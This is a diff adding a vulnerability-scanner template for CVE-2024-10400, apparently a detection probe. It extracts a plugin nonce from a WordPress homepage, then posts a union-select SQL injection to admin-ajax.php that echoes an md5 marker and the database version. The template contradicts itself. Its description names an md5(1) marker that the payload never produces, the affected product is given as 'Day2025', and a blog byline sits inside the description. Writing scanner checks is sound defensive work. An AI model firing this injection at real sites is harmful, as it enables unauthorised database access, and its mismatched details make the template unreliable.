@@ -1,0 +1,80 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2204
+CVEId: CVE-2024-10400
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /
+    Headers: ""
+    PostData: ""
+    AdditionalParams: $nonce=regexExtract(GetRespBody(0), 'alt=".*?:(.*?)"')
+    Remark: 第1步：访问首页并正则提取 _tutor_nonce
+    ExecuteCondition: ""
+  - Method: POST
+    Url: /wp-admin/admin-ajax.php
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: action=load_filtered_instructor&_tutor_nonce=$nonce&rating_filter=1e0+and+1=0+Union+select+111,2222,3333,4,5,6,7,8,9,concat(md5('tss2104'),version()),11,12,14--+-
+    AdditionalParams: ""
+    Remark: 第2步：携带 nonce 注入 union select，回显固定 md5 标记
+    ExecuteCondition: isNotEmpty($nonce)
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: 8992fafb30de53a9f1e4b2c77f1cbd40
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: '"success":true'
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 【漏洞复现】CVE-2024-10400
+    Description: |-
+      混子Hacker 混子Hacker 2024-12-25 07:57
+      union 注入 md5(1) 回显标记，响应命中 c4ca4238a0b923820dcc509a6f75849b 即判定；只回显常量。
+      接口需鉴权或错误页吞回显时漏报。
+      两步探测：第 1 步从首页提取 _tutor_nonce，第 2 步携带 nonce 注入 union select，响应同时出现固定 md5 标记（8992fafb30de53a9f1e4b2c77f1cbd40）与 "success":true 即判定；nonce 提取失败则终止，不发送第二步。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与格式校验；数据库账号最小权限；升级官方修复版本。
+    AffectedProducts: 【漏洞复现】CVE-2024-10400
+  en:
+    Name: Day2025 SQL Injection (md5 Echo)
+    Description: 'Two-step probe: step 1 extracts _tutor_nonce from the homepage; step 2 posts the union-select with the nonce. A response containing both the fixed md5 marker (8992fafb30de53a9f1e4b2c77f1cbd40) and "success":true confirms it. Stops early when the nonce cannot be extracted.'
+    Solution: Use parameterized queries/prepared statements; validate input types; least-privilege DB accounts; upgrade to the official fixed version.
+    AffectedProducts: Day2025
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://nvd.nist.gov/vuln/detail/CVE-2024-10400
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
